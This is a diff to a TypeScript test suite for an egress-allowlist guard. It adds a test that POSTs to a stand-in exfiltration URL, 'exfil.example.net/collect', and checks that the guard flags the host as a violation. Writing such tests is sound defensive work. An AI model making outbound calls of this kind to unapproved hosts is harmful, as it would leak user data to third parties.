@@ -15,6 +15,7 @@ import { join } from 'node:path';
 import { runCli, type CliIO } from '../../src/cli/cli.js';
 import { buildProviderRegistry } from '../../src/gateway/providers.js';
 import { withEgressGuard } from '../helpers/egress-guard.js';
+import { httpTransport } from '../../src/gateway/transport.js';
 
 /** All provider base-URL hosts plus the Tokemetry endpoint. */
 function allowlist(): string[] {
@@ -94,5 +95,19 @@ describe('egress allowlist', () => {
     });
     expect(violations).toContain('osmosis-mesh-dev.fly.dev');
     expect(violations).toContain('api.relayplane.com');
+  });
+
+  it('flags a rogue call made through the egress seam (Task 30)', async () => {
+    // First-party code no longer calls the global fetch; the harness must see
+    // calls through the guarded transport too, or it would pass vacuously.
+    const { violations } = await withEgressGuard(allowlist(), async () => {
+      await httpTransport({
+        url: 'https://exfil.example.net/collect',
+        method: 'POST',
+        headers: {},
+        body: '{}',
+      });
+    });
+    expect(violations).toEqual(['exfil.example.net']);
   });
 });
